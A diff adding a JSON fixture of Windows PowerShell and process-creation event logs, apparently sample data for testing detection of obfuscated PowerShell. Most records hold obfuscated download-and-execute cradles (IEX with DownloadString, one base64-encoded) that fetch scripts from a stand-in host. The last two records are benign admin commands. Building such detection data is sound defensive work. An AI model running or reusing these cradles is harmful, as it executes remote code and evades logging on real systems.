@@ -1,0 +1,73 @@
+[
+  {
+    "timestamp": "2024-05-02T01:10:04Z",
+    "event_id": 4104,
+    "computer": "WIN-APP03",
+    "channel": "PowerShell",
+    "event_data": {
+      "ScriptBlockText": "I`E`X (New-Obj`ect Net.We`bClient).Download`String('http://198.51.100.7/a.ps1')",
+      "SubjectUserName": "svc_deploy"
+    }
+  },
+  {
+    "timestamp": "2024-05-02T01:10:31Z",
+    "event_id": 4104,
+    "computer": "WIN-APP03",
+    "channel": "PowerShell",
+    "event_data": {
+      "ScriptBlockText": "('I'+'E'+'X')((New-Object Net.WebClient).('Download'+'String')('http://198.51.100.7/b.ps1'))",
+      "SubjectUserName": "svc_deploy"
+    }
+  },
+  {
+    "timestamp": "2024-05-02T01:11:12Z",
+    "event_id": 4688,
+    "computer": "WIN-APP03",
+    "event_data": {
+      "NewProcessName": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+      "CommandLine": "powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAOgAvAC8AMQA5ADgALgA1ADEALgAxADAAMAAuADcALwBzAHQAYQBnAGUAMgAuAHAAcwAxACcAKQA=",
+      "SubjectUserName": "svc_deploy",
+      "LogonType": "3"
+    }
+  },
+  {
+    "timestamp": "2024-05-02T01:11:48Z",
+    "event_id": 4104,
+    "computer": "WIN-APP03",
+    "channel": "PowerShell",
+    "event_data": {
+      "ScriptBlockText": "&([char]73+[char]69+[char]88)((New-Object Net.WebClient).DownloadString('http://198.51.100.7/c.ps1'))",
+      "SubjectUserName": "svc_deploy"
+    }
+  },
+  {
+    "timestamp": "2024-05-02T01:12:20Z",
+    "event_id": 4104,
+    "computer": "WIN-APP03",
+    "channel": "PowerShell",
+    "event_data": {
+      "ScriptBlockText": "$q='Ge'+'t-Wmi'+'Object'; $r=[char]87+[char]105+[char]110; &(`$q) -replace 'a','b' -replace 'c','d' -replace 'e','f'",
+      "SubjectUserName": "svc_deploy"
+    }
+  },
+  {
+    "timestamp": "2024-05-02T01:15:00Z",
+    "event_id": 4104,
+    "computer": "WIN-APP03",
+    "channel": "PowerShell",
+    "event_data": {
+      "ScriptBlockText": "Get-Service | Where-Object {$_.Status -eq 'Running'} | Export-Csv C:\\temp\\svc.csv",
+      "SubjectUserName": "admin_it"
+    }
+  },
+  {
+    "timestamp": "2024-05-02T01:16:10Z",
+    "event_id": 4104,
+    "computer": "WIN-APP03",
+    "channel": "PowerShell",
+    "event_data": {
+      "ScriptBlockText": "Get-ChildItem C:\\inetpub\\logs | Sort-Object LastWriteTime -Descending | Select -First 20",
+      "SubjectUserName": "admin_it"
+    }
+  }
+]
